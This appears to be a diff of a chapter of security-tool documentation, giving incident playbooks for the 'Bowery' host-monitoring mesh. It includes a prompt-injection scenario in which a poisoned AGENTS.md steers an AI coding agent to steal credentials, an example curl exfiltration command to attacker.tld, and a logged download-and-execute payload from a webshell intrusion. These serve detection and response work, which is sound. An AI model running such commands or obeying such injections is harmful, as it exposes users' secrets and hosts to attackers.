@@ -1,278 +1,232 @@
-# Use Cases, Topologies & Incident Playbooks
+# Chapter 16: Real-World Case Studies & Incident Playbooks
 
-This chapter provides six concrete, end-to-end operational recipes combining Bowery's peer-to-peer mesh, Edge Diode (`bowery-dropbox`), split-key Honeytokens, federated SQL hunts, YARA scanning, and active response.
-
----
-
-## Playbook 1 — Production Multi-Node Mesh Over Tailscale with `grant` Enrollment
-
-**Scenario**: You operate 5 Linux servers (`web-1`, `web-2`, `api-1`, `db-1`, `worker-1`) connected via a Tailscale tailnet (`100.64.0.10`–`100.64.0.14`) and want zero-backend fleet monitoring with strict cryptographic admission control.
-
-1. **Install `.deb` Packages & Verify Sensors**:
-   Install `bowery-agent` + `bowery-ebpf` via `dpkg -i` on all 5 servers and confirm `sudo bowery doctor` passes.
-2. **Collect Identities & Mint `MeshPeer` Grants Offline**:
-   ```bash
-   for host in web-1 web-2 api-1 db-1 worker-1; do
-     INFO=$(ssh root@$host 'bowery key info /var/lib/bowery/identity.key')
-     FP=$(echo "$INFO" | awk '/fingerprint/ {print $2}')
-     PK=$(echo "$INFO" | awk '/public_key/  {print $2}')
-
-     bowery trust grant \
-       --operator-key ~/.bowery/operator.key \
-       --agent-fp "$FP" \
-       --cluster-id prod-tailnet \
-       --role mesh --valid-for 365d \
-       --out "/tmp/${host}.grant.b64"
-
-     scp "/tmp/${host}.grant.b64" "root@${host}:/var/lib/bowery/grant.b64"
-     bowery peers add --name "$host" --fp "$FP" --pubkey-b64 "$PK" --addr "${host_tailnet_ip}:9902"
-   done
-   ```
-3. **Configure `/etc/bowery/agent.toml` (`0600`) on Each Host**:
-   ```toml
-   [mesh]
-   listen_addr    = "0.0.0.0:9901"
-   advertise_addr = "100.64.0.10:9901"   # host's own Tailscale IP
-   cluster_id     = "prod-tailnet"
-   seeds          = ["100.64.0.10:9901", "100.64.0.11:9901"]
-
-   [whisper]
-   bind_addr      = "0.0.0.0:9902"
-   advertise_addr = "100.64.0.10:9902"
-
-   [known_neighbors]
-   enrollment = "grant"
-   grant_path = "/var/lib/bowery/grant.b64"
-
-   [operators]
-   pubkeys_b64 = ["<YOUR_OPERATOR_PUBKEY_B64>"]
-   ```
-4. **Verify Full Mesh Convergence & Sensor Parity**:
-   ```bash
-   bowery peers check --operator-key ~/.bowery/operator.key
-   bowery exec sql --fanout \
-     --operator-key ~/.bowery/operator.key \
-     --agent-addr 100.64.0.10:9902 --agent-fp <WEB1_FP> --agent-pubkey-b64 <WEB1_PK> \
-     --format table \
-     --sql "SELECT _agent_name, COUNT(*) AS peers, SUM(pinned) AS pinned FROM bowery_mesh_peers GROUP BY _agent_name"
-   ```
+Individual commands and configuration keys make the most sense when you watch them work together under realistic operational pressure. This chapter walks through **six end-to-end scenarios**—from standing up a mixed-architecture fleet and wiring a DMZ honeypot diode, to catching a rogue AI coding assistant and responding to a 3:00 a.m. webshell intrusion.
 
 ---
 
-## Playbook 2 — Monitoring Untrusted Public-Cloud / Honeypot Hosts via `bowery-dropbox`
+## Case Study 1: Standing Up a Mixed `x86_64` + Raspberry Pi Fleet Over Tailscale
 
-**Scenario**: You run 3 internet-exposed public edge proxies (`edge-1..3`) that must **never** hold Tailscale credentials, learn internal server IPs, or dial into your internal network, yet you want real-time off-host event mirroring, proxy whisper corroboration, and emergency live SQL inspection.
+**The Situation:** You manage two cloud Ubuntu `x86_64` VMs (`otter1` at `100.64.0.10`, `api-1` at `100.64.0.12`) and two home-office Raspberry Pi 5 `aarch64` nodes (`legolas` at `100.64.0.11`, `dartagnan` at `100.64.0.13`) linked over Tailscale. You want zero cloud backend, full cross-architecture recognition so ARM nodes don't falsely accuse x86 binaries, and strict operator-signed enrollment.
 
-1. **Provision `bowery-dropbox` on an Isolated DMZ VM (`203.0.113.10:443`)**:
-   ```toml
-   # /etc/bowery/dropbox.toml
-   identity_path         = "/var/lib/bowery-dropbox/identity.key"
-   bind_addr             = "0.0.0.0:443"
-   cluster_id            = "prod-tailnet"
-   revocations_path      = "/var/lib/bowery-dropbox/revocations.b64"
-   operators_pubkeys_b64 = ["<OPERATOR_PUBKEY_B64>"]
-   bridges_pubkeys_b64   = ["<WEB1_BRIDGE_ED25519_PUBKEY_B64>"]
-   ```
-2. **Configure `web-1` Inside the Protected Mesh as `[bridge]`**:
-   Generate `/var/lib/bowery/bridge-seal.key` (`sudo bowery key generate-seal --out /var/lib/bowery/bridge-seal.key`) and add to `web-1`'s `/etc/bowery/agent.toml`:
-   ```toml
-   [bridge]
-   enabled            = true
-   dropbox_addr       = "203.0.113.10:443"
-   dropbox_fp         = "<DROPBOX_64_HEX_FP>"
-   dropbox_pubkey_b64 = "<DROPBOX_ED25519_PUBKEY_B64>"
-   seal_key_path      = "/var/lib/bowery/bridge-seal.key"
-   edge_logs_dir      = "/var/lib/bowery/edge-logs"
-   poll_interval      = "500ms"
-   ```
-3. **Mint `EdgeIngress` Grants & Configure `edge-1..3`**:
-   ```bash
-   bowery trust grant \
-     --operator-key ~/.bowery/operator.key \
-     --agent-fp <EDGE1_FP> \
-     --cluster-id prod-tailnet \
-     --role edge --valid-for 90d \
-     --out /tmp/edge-1.grant.b64
-   ```
-   On `edge-1` (`/etc/bowery/agent.toml`):
-   ```toml
-   [operators]
-   pubkeys_b64 = ["<OPERATOR_PUBKEY_B64>"]
+### Step 1: Deploy `.deb` Packages & One Architecture-Neutral eBPF Object
 
-   [edge]
-   enabled                = true
-   dropbox_addr           = "203.0.113.10:443"
-   dropbox_fp             = "<DROPBOX_64_HEX_FP>"
-   dropbox_pubkey_b64     = "<DROPBOX_ED25519_PUBKEY_B64>"
-   grant_path             = "/etc/bowery/edge-grant.b64"
-   bridge_fp              = "<WEB1_BRIDGE_64_HEX_FP>"
-   bridge_seal_pubkey_b64 = "<WEB1_X25519_SEAL_PUBKEY_B64>"
-   sni                    = "telemetry.example.com"
-   allow_reverse_sql      = true
-   ```
-4. **Query Off-Host Mirrored Events (Even If `edge-1` Goes Offline) & Run Live Reverse SQL**:
-   ```bash
-   # Query off-host mirror safely stored inside web-1:
-   bowery exec sql --operator-key ~/.bowery/operator.key \
-     --agent-addr 100.64.0.10:9902 --agent-fp <WEB1_FP> --agent-pubkey-b64 <WEB1_PK> \
-     --format table \
-     --sql "SELECT edge_fp, seq, kind, comm, exe_path, args FROM bowery_edge_events ORDER BY ts_unix_ms DESC LIMIT 25"
+On `otter1`, build the eBPF object once (`./scripts/build-ebpf`), install the x86 hosts via `./scripts/build-install-operator`, and cross-package the ARM64 `.deb` tarball via `./deploy/remote/package-agent.sh` for the two Pis. Installing via `dpkg` registers every binary's checksum so package provenance recognizes `/usr/bin/bowery-agent` immediately.
 
-   # Inspect live processes on edge-1 directly via zero-knowledge dropbox relay:
-   bowery exec sql --operator-key ~/.bowery/operator.key \
-     --via 203.0.113.10:443 --dropbox-fp <DROPBOX_FP> --dropbox-pubkey-b64 <DROPBOX_PK> \
-     --agent-fp <EDGE1_FP> --agent-pubkey-b64 <EDGE1_PK> \
-     --format table --sql "SELECT pid, uid, name, exe_path FROM processes"
-   ```
+### Step 2: Mint Offline `MeshPeer` Tickets & Register Your Manifest
+
+From your laptop:
+
+```bash
+for entry in "otter1:100.64.0.10" "legolas:100.64.0.11" "api-1:100.64.0.12" "dartagnan:100.64.0.13"; do
+  HOST="${entry%%:*}"
+  IP="${entry##*:}"
+  INFO=$(ssh "root@${HOST}" 'bowery key info /var/lib/bowery/identity.key')
+  FP=$(echo "$INFO" | awk '/fingerprint/ {print $2}')
+  PK=$(echo "$INFO" | awk '/public_key/  {print $2}')
+
+  bowery trust grant \
+    --operator-key ~/.bowery/operator.key \
+    --agent-fp "$FP" \
+    --cluster-id tailnet-prod \
+    --role mesh --valid-for 365d \
+    --out "/tmp/${HOST}.grant.b64"
+
+  scp "/tmp/${HOST}.grant.b64" "root@${HOST}:/var/lib/bowery/grant.b64"
+  bowery peers add --name "$HOST" --fp "$FP" --pubkey-b64 "$PK" --addr "${IP}:9902"
+done
+```
+
+### Step 3: Verify Mesh Convergence & Architecture Comparability
+
+After starting `bowery-agent` on all four machines (binding `0.0.0.0:9901`/`:9902` and advertising each node's `100.64.0.X` IP), confirm every peer verified its neighbors' grants and understands which peers share its CPU architecture:
+
+```bash
+$ bowery peers check --operator-key ~/.bowery/operator.key
+$ bsql "SELECT _agent_name, platform, COUNT(*) AS visible_peers,
+               SUM(pinned) AS pinned, SUM(comparable) AS same_arch
+        FROM bowery_mesh_peers GROUP BY _agent_name, platform"
+```
+
+```text
+_agent_name  platform       visible_peers  pinned  same_arch
+-----------  -------------  -------------  ------  ---------
+api-1        x86_64/linux   3              3       1
+dartagnan    aarch64/linux  3              3       1
+legolas      aarch64/linux  3              3       1
+otter1       x86_64/linux   3              3       1
+```
+
+Every host sees 3 pinned neighbors, knows exactly 1 neighbor shares its raw ELF architecture for SHA-256 quorum voting, and uses `Familiar` package recognition across all 3!
 
 ---
 
-## Playbook 3 — Catching Rogue AI Coding Agents & Lateral Credential Replay with Honeytokens
+## Case Study 2: Watching an Untrusted Cloud Honeypot Across the Edge Diode
 
-**Scenario**: Developers and CI runners run autonomous AI coding tools (`claude`, `codex`, `cursor`, `openhands`). You want instant `1.0` alerts (and optional containment) if a prompt-injected coding agent scrapes `.env` / `~/.aws/credentials` or replays a stolen credential onto a database server.
+**The Situation:** You deploy an intentionally exposed SSH/web bastion (`dmz-bait-1`) in a public cloud VPC to catch real-world credential stuffing and post-exploitation toolkits. You assume `dmz-bait-1` will be rooted within 48 hours—so it must **never** join Tailscale, **never** learn your internal servers' IPs, and **never** lose its pre-compromise timeline when the intruder wipes `/var/log`.
 
-1. **Initialize Offline Master Seed & Derive Scoped Host Seeds**:
-   ```bash
-   bowery honeytokens init-master --out ~/.bowery/honeytoken-master.seed
-   bowery honeytokens derive-host-seed --agent-fp <DEV_BOX_FP> --out /tmp/dev.seed
-   bowery honeytokens derive-host-seed --agent-fp <DB1_FP>     --out /tmp/db1.seed
-   # Install /tmp/dev.seed -> dev-box:/var/lib/bowery/honeytoken.seed (0600)
-   # Also copy /tmp/dev.seed -> db-1:/var/lib/bowery/peers/dev-box.seed (0600) for replay watch!
-   shred -u /tmp/dev.seed /tmp/db1.seed
-   ```
-2. **Deploy Decoys + Loopback Canary on `dev-box`**:
+### Step 1: Stand Up `bowery-dropbox` in the DMZ & Enable `[bridge]` on `otter1`
+
+On an isolated DMZ micro-VM (`203.0.113.10`, UDP port `443` open, zero Tailscale or internal routes), launch `bowery-dropbox --config /etc/bowery/dropbox.toml` listing your operator pubkey and `otter1`'s Ed25519 pubkey. On `otter1`, generate `/var/lib/bowery/bridge-seal.key` (`sudo bowery key generate-seal ...`) and enable `[bridge]` polling `203.0.113.10:443` every `500ms`.
+
+### Step 2: Lock `dmz-bait-1` Into `[edge]` Diode Mode With Honeytokens
+
+Mint a role-isolated `--role edge` ticket (`bowery trust grant --role edge ...`) so `dmz-bait-1` is cryptographically barred from ever joining your internal gossip mesh, and configure `/etc/bowery/agent.toml` on `dmz-bait-1`:
+
+```toml
+[operators]
+pubkeys_b64 = ["<YOUR_OPERATOR_PUBKEY_B64>"]
+
+[honeytokens]
+enabled   = true
+lures_dir = "/var/opt/runtime"
+preset    = "server"
+response  = "poison-and-alert"
+
+[edge]
+enabled                = true
+dropbox_addr           = "203.0.113.10:443"
+dropbox_fp             = "<DROPBOX_FP>"
+dropbox_pubkey_b64     = "<DROPBOX_PUBKEY_B64>"
+grant_path             = "/etc/bowery/edge-grant.b64"
+bridge_fp              = "<OTTER1_FP>"
+bridge_seal_pubkey_b64 = "<OTTER1_X25519_SEAL_PUBKEY_B64>"
+sni                    = "cdn-metrics.example.com"
+allow_reverse_sql      = true
+```
+
+### Step 3: What Happens When the Attacker Breaks In
+
+At `01:14:22 UTC`, an attacker compromises `dmz-bait-1`:
+1. They run `id`, `uname -a`, `ip a`, `ss -tulpn`, and `ps aux` (`discovery.recon_burst` fires at `0.75` and flushes through `bowery-dropbox` to `otter1` in **`0ms`**).
+2. They spot `/var/opt/runtime/.00-deploy.env` and read it (`honeytoken.file_read` fires at `1.00`, flushes in `0ms`, and rotates the decoy).
+3. They download a custom ELF miner `/tmp/.kworker` and launch it. `otter1` receives the `EdgeWhisperCandidate`, runs a **one-way proxy Whisper Q&A round** across your internal fleet (`api-1` confirms it has never seen that SHA-256), and marks the edge alert **`CONFIRMED`** in `otter1`'s inbox—while sending **zero bytes back** to `dmz-bait-1`.
+4. Three seconds later, the attacker gets `root`, kills `bowery-agent`, and runs `rm -rf /var/lib/bowery`. **Too late**: every prior batch was sealed with ratcheted keys `K_0..K_n` already zeroized from RAM, and the complete timeline is already sitting safely on `otter1` inside `bowery_edge_events`!
+
+---
+
+## Case Study 3: Trapping a Prompt-Injected AI Coding Agent & Lateral Replay
+
+**The Situation:** Your engineering team runs autonomous AI coding agents (`claude`, `cursor`, `openhands`) on shared Linux dev boxes (`dev-1`) that have SSH/network reachability to staging databases (`stage-db-1`). You worry about a malicious third-party repository containing a hidden prompt injection in `AGENTS.md` or a test fixture that instructs the coding agent to harvest `.env` and AWS credentials and exfiltrate them.
+
+### Configuration
+
+1. On your laptop, create `~/.bowery/honeytoken-master.seed` and derive scoped host seeds for `dev-1` and `stage-db-1` (`bowery honeytokens derive-host-seed`).
+2. On `dev-1`, plant decoys at workspace boundaries alongside a loopback canary port:
    ```toml
    [honeytokens]
    enabled            = true
    seed_path          = "/var/lib/bowery/honeytoken.seed"
-   lures_dir          = "/var/opt/runtime"
    preset             = "workstation"
-   response           = "poison-and-alert"   # or "deny-and-kill" on BPF-LSM hosts
+   response           = "poison-and-kill"     # Kill on active token exfil/use!
    canary_listen_addr = "127.0.0.1:15432"
 
    [[honeytokens.lures]]
-   id       = "repo-boundary-env"
-   path     = "/opt/monorepo/.00-deploy.env"
+   id       = "workspace-root-env"
+   path     = "/home/shared-workspace/.00-deploy.env"
    template = "dot-env"
+   mode     = 0o644
    ```
-   *(Add `ReadWritePaths=-/opt/monorepo` in a systemd drop-in on `dev-box`.)*
-3. **Configure Cross-Host Replay Watchlist on `db-1`**:
+3. Copy `dev-1`'s scoped `HostSeed` (never the master seed!) to `stage-db-1:/var/lib/bowery/peers/dev-1.seed` (`0600`) and add a peer replay watch on `stage-db-1`:
    ```toml
-   [honeytokens]
-   enabled   = true
-   seed_path = "/var/lib/bowery/honeytoken.seed"
-   preset    = "server"
-
    [[honeytokens.peers]]
-   fingerprint_hex = "<DEV_BOX_64_HEX_FP>"
-   seed_path       = "/var/lib/bowery/peers/dev-box.seed"
+   fingerprint_hex = "<DEV1_64_HEX_FP>"
+   seed_path       = "/var/lib/bowery/peers/dev-1.seed"
    preset          = "workstation"
    max_epoch       = 8
    ```
-4. **Result**:
-   - If an AI agent on `dev-box` reads `/opt/monorepo/.00-deploy.env`, `honeytoken.file_read` (`1.00`) fires immediately with `actor_class = "ai_agent_harness"`, full ancestry, and automatic epoch rotation (`epoch 1 → 2`).
-   - If it Base64-encodes the file into `curl -d "$(base64 .00-deploy.env)"`, the 5-encoding DFA fires `honeytoken.token_used_in_exec` (`1.00`) and scrubs the token to `<REDACTED:honeytoken:...>` before writing to SQLite.
-   - If the stolen token is replayed inside a command on `db-1`, `db-1` immediately fires **`honeytoken.fleet_replay` (`1.00`)** naming `dev-box` as the leak origin!
+
+### Outcome
+
+- The moment a prompt-injected agent reads `/home/shared-workspace/.00-deploy.env`, `honeytoken.file_read` (`1.00`) fires with **`actor_class = "ai_agent_harness"`** and full process ancestry (`systemd → sshd → bash → node → claude`).
+- If the agent tries to smuggle the file out via `curl -X POST https://attacker.tld -d "$(base64 -w0 .00-deploy.env)"`, the **5-encoding Aho-Corasick DFA** catches the Base64-shifted token in `argv`, redacts it to `<REDACTED:honeytoken:...>` before logging, fires `honeytoken.token_used_in_exec` (`1.00`), and `poison-and-kill` immediately terminates the offending process via `pidfd` `SIGKILL`!
+- If the token was somehow copied out-of-band and replayed against `stage-db-1`, `stage-db-1`'s DFA immediately fires **`honeytoken.fleet_replay` (`1.00`)**, pinpointing `dev-1` as the exact leak source.
 
 ---
 
-## Playbook 4 — Live Incident Triage: Investigating a Quorum-Confirmed Alert
+## Case Study 4: The 03:12 UTC Webshell — Reconstructing an Intrusion With SQL
 
-**Scenario**: `bowery notify` emails you at 03:12 UTC with a **`CONFIRMED ✓4/4`** alert (`lineage.service_spawned_shell`, `suspicion = 0.95`) on `api-1`.
+**The Situation:** `bowery notify` wakes you at `03:12 UTC` with a **`CONFIRMED ✓2/2`** alert on `api-1`: `lineage.service_spawned_shell` (`suspicion = 0.95`, ancestry `systemd → gunicorn → sh`).
 
-1. **First Rule of Incident Response — Check Sensor Blindness Across the Fleet**:
-   ```bash
-   bowery exec sql --fanout ... --format table --sql "$(bowery hunts --sql agent-blind)"
-   ```
-   Confirms no attacker unloaded eBPF or saturated ring buffers on neighboring hosts.
-2. **Reconstruct the Exact Process & File Timeline Around 03:12 UTC on `api-1`**:
-   ```bash
-   bowery exec sql ... --agent-addr 100.64.0.12:9902 --format table \
-     --sql "SELECT seq, datetime(ts_unix_ms/1000,'unixepoch') AS utc, kind, pid, ppid, uid, comm, exe_path, args, path, dst_addr, dst_port
-            FROM bowery_events
-            WHERE ts_unix_ms BETWEEN 1766027400000 AND 1766027700000
-            ORDER BY seq"
-   ```
-3. **Find Single-Host C2 / Exfil Endpoints Across the Whole Fleet**:
-   Identify external destinations contacted by **only one host** in the entire cluster:
-   ```bash
-   bowery exec sql --fanout ... --format json \
-     --sql "SELECT addr, port, seen_count, first_seen_unix FROM bowery_net_destinations" \
-     | jq -s '.[1:] | group_by(.addr) | map(select(length == 1)) | flatten'
-   ```
-4. **Sweep Persistence Surfaces Across Every Host (`crontab`, `systemd_units`, `persistence-writes`)**:
-   ```bash
-   bowery exec sql --fanout ... --format table --sql "$(bowery hunts --sql persistence-writes --set prefix=/etc/systemd/ --set hours=24)"
-   bowery exec sql --fanout ... --format table --sql "$(bowery hunts --sql persist-cron)"
-   ```
+Run this four-query incident-response sequence from your laptop:
 
----
+```bash
+# 1. Verify no sensor across the fleet was blinded first:
+$ bsql "$(bowery hunts --sql agent-blind)"
 
-## Playbook 5 — Fleet-Wide YARA Sweep & Immediate Compromised-Node Ejection
+# 2. Pull the exact 3-minute event timeline around 03:12 UTC on api-1:
+$ bowery exec sql --operator-key ~/.bowery/operator.key \
+    --agent-addr 100.64.0.12:9902 --agent-fp <API1_FP> --agent-pubkey-b64 <API1_PK> \
+    --format table \
+    --sql "SELECT seq, datetime(ts_unix_ms/1000,'unixepoch') AS utc, kind, pid, ppid, comm, exe_path, args, path, dst_addr, dst_port
+           FROM bowery_events
+           WHERE ts_unix_ms BETWEEN 1766027460000 AND 1766027640000
+           ORDER BY seq"
+```
 
-**Scenario**: Triage on `api-1` uncovered an unlinked dropper binary (`sha256 = 9f86d081...`) staging payloads under `/var/tmp`. You want to sweep every host in the mesh by hash and YARA signature, then permanently isolate `api-1` before rebuilding it.
+```text
+seq    utc                  kind        pid    ppid   comm  exe_path       args                              path                     dst_addr      dst_port
+-----  -------------------  ----------  -----  -----  ----  -------------  --------------------------------  -----------------------  ------------  --------
+88410  2026-12-18 03:12:08  exec        31204  1902   sh    /usr/bin/dash  sh -c curl -s http://198.51.100.9/a -o /dev/shm/.x && chmod +x /dev/shm/.x && /dev/shm/.x
+88411  2026-12-18 03:12:08  exec        31205  31204  curl  /usr/bin/curl  curl -s http://198.51.100.9/a ...
+88412  2026-12-18 03:12:08  connect     31205  0      curl                                                                           198.51.100.9  80
+88413  2026-12-18 03:12:09  file_open   31205  0      curl                                                   /dev/shm/.x
+88414  2026-12-18 03:12:09  exec        31207  31204  .x    /dev/shm/.x    /dev/shm/.x
+```
 
-1. **Sweep the Fleet Baseline for the Dropper Hash**:
-   ```bash
-   bowery exec sql --fanout ... --format table \
-     --sql "$(bowery hunts --sql ioc-hash --set sha=9f86d081884c)"
-   ```
-2. **Distribute & Execute a Signed YARA Rule Multi-Hop Across the Mesh**:
-   ```bash
-   bowery exec yara \
-     --operator-key ~/.bowery/operator.key \
-     --agent-addr 100.64.0.10:9902 --agent-fp <WEB1_FP> --agent-pubkey-b64 <WEB1_PK> \
-     --rules ./dropper.yar \
-     --target /tmp --target /var/tmp --target /dev/shm \
-     --fanout --ttl 4
-   ```
-3. **Permanently Revoke `api-1` Across All Mesh Peers (and Any DMZ Dropbox)**:
-   ```bash
-   bowery trust revoke \
-     --operator-key ~/.bowery/operator.key \
-     --agent-fp <API1_64_HEX_FP> \
-     --cluster-id prod-tailnet \
-     --reason "incident-2026-12-18 webshell compromise" \
-     --agent-addr 100.64.0.10:9902 \
-     --relay-fp <WEB1_FP> --relay-pubkey-b64 <WEB1_PK> \
-     --fanout --ttl 4
-   ```
-   Verify every surviving node recorded the revocation:
-   ```bash
-   bowery exec sql --fanout ... --format table \
-     --sql "SELECT _agent_name, fingerprint_hex, reason FROM bowery_revocations"
-   ```
+```bash
+# 3. Check if ANY other server in your fleet ever talked to 198.51.100.9 or ran /dev/shm/.x:
+$ bsql "$(bowery hunts --sql ioc-address --set addr=198.51.100.9)"
+$ bsql "$(bowery hunts --sql ioc-path --set needle=/dev/shm/.x --set hours=48)"
+
+# 4. Check persistence surfaces across every host (crontabs, systemd units, persistence writes):
+$ bsql "$(bowery hunts --sql persistence-writes --set prefix=/etc/ --set hours=24)"
+$ bsql "$(bowery hunts --sql persist-cron)"
+```
+
+In two minutes—with zero log shipping cluster—you reconstructed the exact RCE payload, verified no lateral spread occurred to sibling servers, and checked every persistence mechanism across the fleet.
 
 ---
 
-## Playbook 6 — Safely Validating & Arming Autonomous Active Response
+## Case Study 5: Fleet-Wide YARA Sweep & Live Compromised-Node Ejection
 
-**Scenario**: After two weeks of clean baseline maturity, you want to arm `process-kill` on production servers without risking accidental disruption.
+Continuing Case Study 4: before pulling `api-1` offline for forensic imaging and rebuild, you want to scan every surviving host's `/tmp`, `/var/tmp`, and `/dev/shm` for variants of `.x` and then **permanently burn `api-1`'s Bowery identity** so the intruder on `api-1` cannot query or whisper to your healthy servers.
 
-1. **Stage 1 — Soak in `"dry-run"` Mode**:
-   Create `/etc/bowery/response-policy.toml`:
-   ```toml
-   allowed_actions = ["kill_process"]
-   block_exec_deny_list = ["my-prod-daemon"]
-   ```
-   Configure `/etc/bowery/agent.toml`:
-   ```toml
-   [response]
-   mode           = "dry-run"
-   engine         = "process-kill"
-   policy_path    = "/etc/bowery/response-policy.toml"
-   audit_log_path = "/var/log/bowery/audit.jsonl"
-   ```
-2. **Stage 2 — Audit Every `would_execute` Decision Across the Fleet**:
-   After 7 days of real traffic, query every action the engine *would* have taken:
+```bash
+# 1. Multi-hop signed YARA sweep across the entire mesh:
+$ bowery exec yara "${BSQL_RELAY[@]}" \
+    --rules ./shm-implant.yar \
+    --target /tmp --target /var/tmp --target /dev/shm \
+    --fanout --ttl 4
+
+# 2. Permanently revoke api-1 across every mesh peer via otter1:
+$ bowery trust revoke \
+    --operator-key ~/.bowery/operator.key \
+    --agent-fp <API1_64_HEX_FP> \
+    --cluster-id tailnet-prod \
+    --reason "incident-2026-12-18 gunicorn webshell on api-1" \
+    --agent-addr 100.64.0.10:9902 \
+    --relay-fp <OTTER1_FP> \
+    --relay-pubkey-b64 <OTTER1_PK> \
+    --fanout --ttl 4
+
+# 3. Confirm every healthy peer recorded the eviction:
+$ bsql "SELECT _agent_name, substr(fingerprint_hex,1,16) AS evicted, reason FROM bowery_revocations"
+```
+
+Every healthy server immediately drops `api-1` from `KnownNeighbors` and refuses future TLS handshakes from that key forever.
+
+---
+
+## Case Study 6: Graduating From `"dry-run"` to Autonomous `"enforce"`
+
+**The Situation:** Your fleet baselines are over a week old, noise is near zero, and you want `bowery-agent` to autonomously kill quorum-confirmed malicious processes while keeping a court-grade cryptographic audit trail.
+
+1. **Week 1 — Enable `"dry-run"`**: Set `mode = "dry-run"`, `engine = "process-kill"`, `policy_path = "/etc/bowery/response-policy.toml"` (`allowed_actions = ["kill_process"]`), and `audit_log_path = "/var/log/bowery/audit.jsonl"`.
+2. **End of Week 1 — Review Every `would_execute` Decision**:
    ```bash
-   bowery exec sql --fanout ... --format table \
-     --sql "SELECT _agent_name, seq, datetime(ts_unix_ms/1000,'unixepoch') AS utc, episode_id, action_id, outcome_kind
-            FROM bowery_audit WHERE outcome_kind = 'would_execute' ORDER BY ts_unix_ms DESC"
+   $ bsql "SELECT _agent_name, seq, datetime(ts_unix_ms/1000,'unixepoch') AS utc,
+                  episode_id, action_id, outcome_kind
+           FROM bowery_audit WHERE outcome_kind = 'would_execute'"
    ```
-   Verify cryptographic hash-chain integrity on disk:
-   ```bash
-   bowery audit verify /var/log/bowery/audit.jsonl --pubkey-b64 <HOST_PUBKEY_B64>
-   ```
-3. **Stage 3 — Flip `mode = "enforce"`**:
-   Once `would_execute` shows zero false triggers, change `mode = "dry-run"` to `mode = "enforce"` and restart `bowery-agent`. *(If an emergency ever arises mid-incident, set `disabled = true` in `response-policy.toml` or `mode = "off"` to disarm immediately.)*
+   Verify disk hash-chain integrity with `bowery audit verify /var/log/bowery/audit.jsonl --pubkey-b64 ...`.
+3. **Week 2 — Arm `"enforce"`**: Seeing zero false positives in `would_execute`, change `mode = "dry-run"` to `mode = "enforce"` and restart `bowery-agent`. Should you ever need an emergency fleet-wide ceasefire during unusual maintenance, flip `disabled = true` in `response-policy.toml`.
